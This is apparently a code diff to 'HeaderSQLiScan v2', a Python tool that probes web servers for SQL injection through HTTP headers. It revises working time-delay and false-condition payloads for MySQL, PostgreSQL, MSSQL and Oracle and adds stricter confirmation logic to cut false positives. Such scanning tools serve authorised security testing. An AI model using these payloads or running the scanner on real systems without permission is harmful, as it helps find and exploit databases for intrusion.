@@ -82,7 +82,7 @@ DBMS_TIME = {
         "' AND (SELECT {s} FROM (SELECT(SLEEP({s})))x)-- ",
     ],
     "postgres": [
-        "nvn'||(SELECT pg_sleep({s}))||'nvn",
+        "nvn'||(SELECT '' FROM pg_sleep({s}))||'nvn",
         "';SELECT pg_sleep({s})--",
     ],
     "mssql": [
@@ -96,7 +96,7 @@ DBMS_TIME = {
 }
 DBMS_FALSE = {
     "mysql": 'nvn"xor(if(1=2,SLEEP(6),0))xor"nvn',
-    "postgres": "nvn'||(SELECT CASE WHEN 1=2 THEN pg_sleep(6) ELSE 0 END)||'nvn",
+    "postgres": "nvn'||(SELECT CASE WHEN 1=2 THEN (SELECT '' FROM pg_sleep(6)) ELSE '' END)||'nvn",
     "mssql": "nvn';IF (1=2) WAITFOR DELAY '0:0:6'--",
     "oracle": "nvn'||(SELECT CASE WHEN 1=2 THEN dbms_pipe.receive_message('a',6) ELSE 0 END FROM dual)||'nvn",
 }
@@ -285,10 +285,12 @@ def time_candidate(baseline, attack, args):
     )
 
 
-def verify_time(url, method, header, dbms, encoder, static_headers, template, args):
-    series = {"baseline": [], "true6": [], "false6": [], "true3": [], "zero": []}
+def verify_time(url, method, header, dbms, encoder, static_headers, template, args, _second=False):
+    names = ("baseline", "true6", "false6", "true3", "zero")
+    series = {name: [] for name in names}
+    meta_series = {name: [] for name in names}
     false_template = DBMS_FALSE[dbms]
-    for _ in range(args.verify_rounds):
+    for _ in range(max(1, args.verify_rounds)):
         benign = encode_value(BASE_HEADERS[header], encoder)
         probes = [
             ("baseline", benign),
@@ -299,18 +301,79 @@ def verify_time(url, method, header, dbms, encoder, static_headers, template, ar
         ]
         for name, value in probes:
             r = probe(url, method, header, value, static_headers, args)
-            series[name].append(r["elapsed"] if r.get("ok") else None)
+            if r.get("ok"):
+                series[name].append(r["elapsed"])
+                meta_series[name].append({
+                    "elapsed": r.get("elapsed"),
+                    "status": r.get("status"),
+                    "hash": r.get("hash"),
+                    "len": r.get("len"),
+                })
+            else:
+                series[name].append(None)
+                meta_series[name].append(None)
     m = {k: median(v) for k, v in series.items()}
     if any(m[k] is None for k in m):
-        return "unverified-error", m
+        return "unverified-error", {"medians": m}
+
+    base_items = [x for x in meta_series["baseline"] if x]
+    true_items = [x for x in meta_series["true6"] + meta_series["true3"] if x]
+    baseline_statuses = {x["status"] for x in base_items}
+    true_statuses = {x["status"] for x in true_items}
+    baseline_hashes = {x["hash"] for x in base_items}
+    true_hashes = {x["hash"] for x in true_items}
+    baseline_lens = [x["len"] for x in base_items]
+
+    require_status = not getattr(args, "allow_status_change", False)
+    allow_dynamic_body = getattr(args, "allow_dynamic_body", False)
+    status_ok = True
+    if require_status:
+        status_ok = (bool(base_items) and len(baseline_statuses) == 1
+                     and true_statuses == baseline_statuses)
+    body_ok = True
+    if allow_dynamic_body:
+        med_len = statistics.median(baseline_lens) if baseline_lens else 0
+        tolerance = max(1.0, abs(getattr(args, "body_len_tolerance", 0.1)) * max(1, med_len))
+        body_ok = bool(true_items) and all(
+            abs(x["len"] - med_len) <= tolerance for x in true_items)
+    else:
+        body_ok = (bool(base_items) and len(baseline_hashes) == 1
+                   and true_hashes <= baseline_hashes)
+
     confirmed = (
         m["true6"] >= m["baseline"] + args.confirm_delta
         and m["true3"] >= m["baseline"] + args.confirm_ratio
         and m["false6"] <= m["baseline"] + args.negative_tolerance
         and m["zero"] <= m["baseline"] + args.negative_tolerance
         and m["true6"] > m["true3"]
+        and status_ok
+        and body_ok
     )
-    return ("confirmed" if confirmed else "candidate-false-positive"), m
+    meta = {
+        "medians": m,
+        "status_ok": status_ok,
+        "body_ok": body_ok,
+        "baseline_statuses": sorted(baseline_statuses),
+        "true_statuses": sorted(true_statuses),
+        "baseline_hashes": sorted(baseline_hashes),
+        "true_hashes": sorted(true_hashes),
+        "baseline_lens": baseline_lens,
+    }
+
+    if (confirmed and getattr(args, "require_second_template", True)
+            and not _second and not args.all_payloads):
+        alternates = [t for t in DBMS_TIME[dbms] if t != template]
+        if alternates:
+            alt = alternates[0]
+            v2, m2 = verify_time(url, method, header, dbms, encoder,
+                                 static_headers, alt, args, _second=True)
+            meta["second_template"] = alt
+            meta["second_verification"] = m2
+            if v2 != "confirmed":
+                confirmed = False
+                meta["second_verdict"] = v2
+
+    return ("confirmed" if confirmed else "candidate-false-positive"), meta
 
 
 def error_hit(result):
@@ -503,8 +566,19 @@ def main():
     p.add_argument("--confirm-delta", type=float, default=3.5)
     p.add_argument("--confirm-ratio", type=float, default=1.2)
     p.add_argument("--negative-tolerance", type=float, default=1.5)
+    p.add_argument("--allow-status-change", action="store_true",
+                   help="do not require baseline/attack status equality for time confirmation")
+    p.add_argument("--allow-dynamic-body", action="store_true",
+                   help="allow body changes; require length tolerance instead of body hash")
+    p.add_argument("--body-len-tolerance", type=float, default=0.1,
+                   help="allowed body length delta when --allow-dynamic-body")
+    p.add_argument("--no-second-template", dest="require_second_template", action="store_false",
+                   help="disable second independent time-template confirmation")
+    p.set_defaults(require_second_template=True)
     p.add_argument("--out", default="header_sqli_results.jsonl")
     p.add_argument("--vuln", default="header_sqli_confirmed.txt")
+    p.add_argument("--leads", default="header_sqli_leads.txt",
+                   help="error-probable leads output (separate from confirmed)")
     p.add_argument("--evidence-dir", default="header_sqli_evidence", help="raw evidence dir (0700, files 0600)")
     p.add_argument("--capture-all", action="store_true", help="save raw request+response for EVERY probe")
     p.add_argument("--full-jsonl", action="store_true", help="include response bodies/headers in JSONL (sensitive, large)")
@@ -530,6 +604,8 @@ def main():
         stamp = datetime.now().strftime("%Y%m%d-%H%M%S")
         args.out = timestamp_path(args.out, stamp)
         args.vuln = timestamp_path(args.vuln, stamp)
+        if args.leads:
+            args.leads = timestamp_path(args.leads, stamp)
 
     if args.randomize:
         random.seed(args.seed) if args.seed is not None else random.seed()
@@ -598,6 +674,8 @@ def main():
         open(args.out, "w", encoding="utf-8").close()
     if args.vuln and not args.resume:
         open(args.vuln, "w", encoding="utf-8").close()
+    if args.leads and not args.resume:
+        open(args.leads, "w", encoding="utf-8").close()
 
     log("HeaderSQLiScan v2: urls=%d jobs=%d planned=%d dbms=%s encoders=%s time=%s error=%s capture_all=%s full_jsonl=%s randomize=%s"
         % (len(urls), len(jobs), planned, ",".join(dbms_list), ",".join(encoders),
@@ -658,7 +736,15 @@ def main():
                 if args.vuln:
                     with open(args.vuln, "a", encoding="utf-8") as fh:
                         for rec in recs:
-                            if rec["verdict"] in ("confirmed", "error-probable"):
+                            if rec["verdict"] == "confirmed":
+                                fh.write("%s | %s | %s | %s | %s | %s | %s\n" % (
+                                    rec["url"], rec["method"], rec["header"], rec["dbms"],
+                                    rec["encoder"], rec["verdict"],
+                                    json.dumps(rec.get("verification"))))
+                if args.leads:
+                    with open(args.leads, "a", encoding="utf-8") as fh:
+                        for rec in recs:
+                            if rec["verdict"] == "error-probable":
                                 fh.write("%s | %s | %s | %s | %s | %s | %s\n" % (
                                     rec["url"], rec["method"], rec["header"], rec["dbms"],
                                     rec["encoder"], rec["verdict"],
